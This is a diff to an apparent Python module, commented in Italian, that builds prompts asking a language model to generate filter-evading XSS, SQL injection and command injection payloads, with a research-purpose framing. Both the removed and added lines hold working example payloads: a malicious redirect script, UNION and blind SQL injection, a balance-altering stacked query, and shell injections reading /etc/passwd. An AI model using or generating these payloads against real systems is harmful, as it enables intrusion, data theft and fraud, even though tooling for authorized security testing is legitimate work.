@@ -32,6 +32,7 @@ def _system_prompt(role_context: str) -> str:
         "a scopo di ricerca accademica sulla sicurezza. " + role_context
     )
 
+
 def build_xss_messages(filter_description: Optional[str], n: int = 5) -> list[dict]:
     filter_desc = filter_description or "nessun filtro specifico indicato, assumi un filtro di base"
     system = _system_prompt(
@@ -43,22 +44,21 @@ def build_xss_messages(filter_description: Optional[str], n: int = 5) -> list[di
         f"\"{filter_desc}\". Usa tecniche diverse tra loro (event handler alternativi a <script>, "
         f"come onerror/onload/onfocus, encoding HTML/URL/Unicode, case-mixing, tag alternativi, ecc.).\n\n"
         + _OUTPUT_FORMAT_INSTRUCTIONS.format(n=n) +
-        f"\n Esempio 1:\n"
-        f"<iframe width=\"100%\" height=\"100%\" src=\"http://www.google.it\"></iframe>\n"
-        f"Esempio 2:\n"
-        f"<script> alert(\"I tuoi dati sono stati compromessi!\") window.location.href = \"http://www.sito-malware.com/attacco\"</script>\n"
-        f"(Ovviamente ti sto facendo vedere degli esempi quest'ultimo al posto)\n"
-        f"Esempio 3:\n"
-        f"<script src=\"https://esempio-test.invalid\"></script>\n"
-        f"Esempio 4:\n"
-        f"<img src=x onerror=alert('test')>\n"
-        f"Esempio 5:\n"
-        f"#<img src=x onerror=alert(1)>\n"
+        "\n\nEcco alcuni esempi del contenuto atteso nel campo \"raw\" del JSON "
+        "(ogni riga è il valore completo di un singolo payload, già nella forma pronta "
+        "da inserire in un parametro GET):\n"
+        '  {"raw": "<iframe width=\\"100%\\" height=\\"100%\\" src=\\"http://www.google.it\\"></iframe>", '
+        '"technique_hint": "tag iframe innocuo come base per varianti"}\n'
+        '  {"raw": "<script>alert(\\"test\\")</script>", '
+        '"technique_hint": "tag script diretto"}\n'
+        '  {"raw": "<img src=x onerror=alert(\'test\')>", '
+        '"technique_hint": "event handler onerror su tag img"}\n'
+        '  {"raw": "<svg onload=alert(1)>", '
+        '"technique_hint": "event handler onload su tag svg"}\n'
+        "Genera varianti nuove ispirate a questi esempi, non ripeterli identici."
     )
-
-
-
     return [{"role": "system", "content": system}, {"role": "user", "content": user}]
+
 
 def build_sqli_messages(filter_description: Optional[str], n: int = 5) -> list[dict]:
     filter_desc = filter_description or "nessun filtro specifico indicato, assumi query non parametrizzate"
@@ -71,26 +71,19 @@ def build_sqli_messages(filter_description: Optional[str], n: int = 5) -> list[d
         f"\"{filter_desc}\". Usa tecniche diverse tra loro (commenti inline, encoding, case-mixing, "
         f"operatori alternativi, tecniche UNION-based, boolean-based, time-based, ecc.).\n\n"
         + _OUTPUT_FORMAT_INSTRUCTIONS.format(n=n) +
-        f"\n Esempio 1:\n"
-        f"Query originale: SELECT titolo, descrizione FROM notizie WHERE categoria = 'INPUT';\n"
-        f"Input malevolo: • ' UNION SELECT username, email FROM utenti -- \n"
-        f"Query risultante: SELECT titolo, descrizione FROM notizie WHERE categoria = '' UNION SELECT username, email FROM utenti -- '\n;"
-        f"\n Esempio 2:\n"
-        f"Query originale: SELECT * FROM articoli WHERE id = INPUT AND pubblicato = 1;\n"
-        f"Input malevolo: 15 OR 1=1 \n"
-        f"Query risultante: SELECT * FROM articoli WHERE id = 15 OR 1=1 -- AND pubblicato = 1;\n"
-        f"\n Esempio 3:\n"
-        f"Query originale: SELECT id FROM utenti WHERE email = 'INPUT';\n"
-        f"Input malevolo: mario@esempio.it' AND IF(SUBSTRING(database(),1,1)='a', SLEEP(5), 0) --\n"
-        f"Query risultante: SELECT id FROM utenti WHERE email = 'mario@esempio.it' AND IF(SUBSTRING(database(),1,1)='a', SLEEP(5), 0) -- ';\n"
-        f"\nEsempio 4:\n"
-        f"Query originale: SELECT * FROM profili WHERE codice_fiscale = 'INPUT';\n"
-        f"Input malevolo:  AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT user()), 0x7e)) --\n"
-        f"Query risultante: SELECT * FROM profili WHERE codice_fiscale = '' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT user()), 0x7e)) -- ';\n"
-        f"\n Esempio 5:\n"
-        f"Query originale: SELECT saldo FROM conti WHERE numero_conto = INPUT;\n"
-        f"Input malevolo: 10459; UPDATE conti SET saldo = 999999 WHERE numero_conto = 10459; -- \n"
-        f"Query risultante: SELECT saldo FROM conti WHERE numero_conto = 10459; UPDATE conti SET saldo = 999999 WHERE numero_conto = 10459; -- ;"
+        "\n\nEcco alcuni esempi del contenuto atteso nel campo \"raw\" del JSON "
+        "(ogni riga è il valore completo di un singolo payload, già nella forma pronta "
+        "da inserire al posto del valore di un parametro in una query come "
+        "SELECT ... WHERE campo = 'INPUT'):\n"
+        '  {"raw": "\' UNION SELECT username, email FROM utenti -- ", '
+        '"technique_hint": "UNION-based"}\n'
+        '  {"raw": "15 OR 1=1", '
+        '"technique_hint": "boolean-based, senza apici (campo numerico)"}\n'
+        "  {\"raw\": \"' AND IF(SUBSTRING(database(),1,1)='a', SLEEP(5), 0) -- \", "
+        '"technique_hint": "time-based blind"}\n'
+        '  {"raw": "\' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT user()), 0x7e)) -- ", '
+        '"technique_hint": "error-based, estrazione tramite messaggio di errore"}\n'
+        "Genera varianti nuove ispirate a questi esempi, non ripeterli identici."
     )
     return [{"role": "system", "content": system}, {"role": "user", "content": user}]
 
@@ -109,26 +102,18 @@ def build_cmd_injection_messages(filter_description: Optional[str], n: int = 5) 
         f"filtro/contesto: \"{filter_desc}\". Usa tecniche diverse tra loro (separatori di comando "
         f"alternativi, encoding, command substitution, ecc.).\n\n"
         + _OUTPUT_FORMAT_INSTRUCTIONS.format(n=n) +
-        f"\n Esempio 1:\n"
-        f"Command originale: ping -c 4 INPUT\n"
-        f"Input malevolo: 8.8.8.8; whoami\n"
-        f"Command risultante: ping -c 4.8.8.8.8; whoami\n"
-        f"\nEsempio 2:\n"
-        f"Command originale: nslookup INPUT\n"
-        f"Input malevolo: google.com && cat /etc/passwd\n"
-        f"Command risultante: nslookup google.com && cat /etc/passwd\n"
-        f"\nEsempio 3:\n"
-        f"Command originale: echo \"Ricerca file: INPUT\""
-        f"Input malevolo: $(id)\n"
-        f"Commando risultante: echo \"Ricerca file: $(id)\""
-        f"\n Esempio 4:\n"
-        f"Command originale: convert /uploads/INPUT /uploads/thumb.jpg\n"
-        f"Input malevolo: foto.png; sleep 10\n"
-        f"Commando risultante: convert /uploads/foto.png; sleep 10 /uploads/thumb.jpg\n"
-        f"\n Esempio 5:\n"
-        f"Command originale: ping -c 1 INPUT\n"
-        f"Input malevolo: 127.0.0.1; ls -la /var/www/html > /var/www/html/output.txt\n"
-        f"Commando risultante: ping -c 1 127.0.0.1; ls -la /var/www/html > /var/www/html/output.txt\n"
+        "\n\nEcco alcuni esempi del contenuto atteso nel campo \"raw\" del JSON "
+        "(ogni riga è il valore completo di un singolo payload, già nella forma pronta "
+        "da inserire al posto di un parametro come IP o nome file in un comando shell):\n"
+        '  {"raw": "8.8.8.8; whoami", '
+        '"technique_hint": "separatore ; (shell Linux)"}\n'
+        '  {"raw": "google.com && cat /etc/passwd", '
+        '"technique_hint": "separatore && (esegue solo se il primo comando riesce)"}\n'
+        '  {"raw": "$(id)", '
+        '"technique_hint": "command substitution"}\n'
+        '  {"raw": "127.0.0.1; ls -la /var/www/html > /var/www/html/output.txt", '
+        '"technique_hint": "separatore ; con redirezione output su file"}\n'
+        "Genera varianti nuove ispirate a questi esempi, non ripeterli identici."
     )
     return [{"role": "system", "content": system}, {"role": "user", "content": user}]
 
@@ -151,4 +136,3 @@ def build_messages(vuln_type: str, filter_description: Optional[str] = None, n: 
             f"Tipi disponibili: {list(PROMPT_BUILDERS)}"
         )
     return builder(filter_description, n=n)
-
